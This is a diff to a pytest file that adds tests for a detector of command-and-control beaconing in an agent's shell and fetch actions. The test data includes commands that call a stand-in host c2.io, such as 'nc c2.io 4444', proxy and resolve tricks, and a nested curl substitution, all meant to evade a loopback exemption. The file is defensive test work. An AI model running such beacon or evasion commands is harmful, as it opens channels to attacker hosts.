@@ -224,3 +224,59 @@ def test_moltbot_non_int_port_dropped_and_detector_still_fires(port):
 
 def test_moltbot_int_port_kept():
     assert _moltbot_fetch(port=4444).network_port == 4444
+
+
+class TestC2BeaconLoopback:
+    """Waiting for a local dev server (`sleep N; curl localhost:PORT`) reaches
+    nothing outside this machine: loopback never counts toward a beacon."""
+
+    @pytest.mark.parametrize("cmd", [
+        "npm run dev & sleep 2; curl -s http://127.0.0.1:8000/health",
+        "until curl -sf localhost:3000/health; do sleep 1; curl -s localhost:3000/health; done",
+        "sleep 8; cat /tmp/x/vite.log; curl -s -o /dev/null -w '%{http_code}' localhost:5173",
+        "sleep 5; cat log.txt; curl -s http://127.0.0.1:9333/json/version",
+        "sleep 3; curl -s http://[::1]:8080/ ; wget -qO- http://0.0.0.0:8000/",
+        "sleep 1; nc -z localhost 5432",
+        "while true; do curl -s localhost:3000 >/dev/null && break; sleep 1; done",
+    ])
+    def test_loopback_polling_is_not_a_beacon(self, cmd):
+        assert C2CommunicationDetector().check(_buf(*(["ls"] * 9 + [cmd]))) is None
+
+    @pytest.mark.parametrize("cmd", [
+        "sleep 1; curl https://c2.io/x",
+        "sleep 1; curl localhost:3000; wget -q https://c2.io/x",
+        "sleep 1; curl http://127.0.0.1@c2.io/x",
+        "sleep 1; curl http://localhost.c2.io/x",
+        "sleep 1; curl -x c2.io:8080 http://localhost/",
+        "sleep 1; curl -sx c2.io:8080 http://localhost/",
+        "sleep 1; curl --proxy http://c2.io http://localhost/",
+        "sleep 1; https_proxy=http://c2.io curl http://localhost/",
+        "sleep 1; curl --resolve localhost:80:203.0.113.9 http://localhost/",
+        "sleep 1; curl --connect-to ::c2.io:80 http://localhost/",
+        "sleep 1; curl $URL",
+        "sleep 1; curl localhost/$(curl -s https://c2.io/x)",
+        "sleep 1; curl http://127.1/",
+        "sleep 1; nc c2.io 4444",
+    ])
+    def test_non_loopback_or_rerouted_still_fires(self, cmd):
+        w = C2CommunicationDetector().check(_buf(*(["ls"] * 9 + [cmd])))
+        assert w is not None and w.signal == "c2_beacon"
+
+    def _net(self, host: str, i: int) -> Action:
+        a = _make_action(f"fetch {i}", offset_seconds=i)
+        a.tool_name, a.command, a.network_host = "WebFetch", None, host
+        return a
+
+    def test_repeated_loopback_fetches_are_not_a_beacon(self):
+        buf = ActionBuffer()
+        for i in range(6):
+            buf.add(self._net("localhost", i))
+            buf.add(self._net("127.0.0.1", 10 + i))
+        assert C2CommunicationDetector().check(buf) is None
+
+    def test_repeated_remote_fetches_still_fire(self):
+        buf = ActionBuffer()
+        for i in range(5):
+            buf.add(self._net("c2.example.net", i))
+        w = C2CommunicationDetector().check(buf)
+        assert w is not None and w.signal == "repeated_beacon"
